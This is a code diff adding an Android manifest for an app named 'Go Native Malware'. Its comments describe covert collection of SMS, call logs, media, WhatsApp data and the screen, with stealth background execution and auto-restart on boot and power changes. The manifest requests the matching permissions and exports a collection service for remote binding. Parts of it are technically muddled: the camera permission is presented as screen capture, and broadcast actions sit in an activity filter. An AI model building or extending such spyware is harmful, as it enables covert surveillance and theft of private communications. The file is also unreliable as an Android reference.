@@ -1,0 +1,74 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!-- 
+ * Android Manifest - Go Native Malware Integration (Root)
+ * Modular design with 8+ submodules (SMS, CallLogs, Media, WhatsApp, Screen, AutoStart)
+ * Stealth features: Background execution, low memory footprint (~15MB), boot/power recovery hooks
+ -->
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="com.example.nativebridge">
+
+    <!-- Permissions for Data Collection (Low-Overhead API Calls) -->
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />
+    
+    <!-- Foreground Service (Android 8.0+) for Persistent Background Operation -->
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+
+    <!-- Boot/Power Recovery Hooks for Auto-Restart After Reboot/Charge Cycles -->
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    
+    <!-- Screen Capture (SurfaceFlinger Hook) for Silent Live Streaming -->
+    <uses-permission android:name="android.permission.CAMERA" />
+
+    <!-- Native Library Loading (Go Shared Library Integration) -->
+    <meta-data android:name="android.app.lib_name" value="goandroidmalware" />
+
+    <!-- Main Application (User-Friendly UI Layer with 4 Buttons: Init, Collect, Status, Stop) -->
+    <application
+        android:name=".NativeMalwareApplication"
+        android:label="Go Native Malware"
+        android:icon="@drawable/ic_run">
+
+        <!-- NativeActivity Base (Loads Go Shared Library via System.loadLibrary()) -->
+        <activity 
+            android:name=".MainActivity"
+            android:theme="@style/Theme.AppCompat.NoActionBar">
+            
+            <!-- Activity Intent Filters for Broadcast Receiver Hooks -->
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+                
+                <!-- Boot Completion Hook (Auto-Restart After Power-On/Reboot) -->
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                
+                <!-- Power Connection/Disconnection Hooks (Low-Memory Swap Recovery) -->
+                <action android:name="android.intent.action.ACTION_POWER_CONNECTED" />
+                <action android:name="android.intent.action.ACTION_POWER_DISCONNECTED" />
+                
+                <!-- Battery Status Changes Hook (Continuous Monitoring for Persistent Collection) -->
+                <action android:name="android.intent.action.BATTERY_CHANGED" />
+            </intent-filter>
+        </activity>
+
+        <!-- ForegroundCollectionService (Android 8.0+ Visibility via Notification Bar) -->
+        <service 
+            android:name=".services.ForegroundCollectionService"
+            android:enabled="true"
+            android:exported="true">
+            
+            <!-- Service Intent Filter for Remote Admin Binding -->
+            <intent-filter>
+                <action android:name="com.example.nativebridge.services.ForegroundCollectionService" />
+            </intent-filter>
+        </service>
+
+    </application>
+
+</manifest>
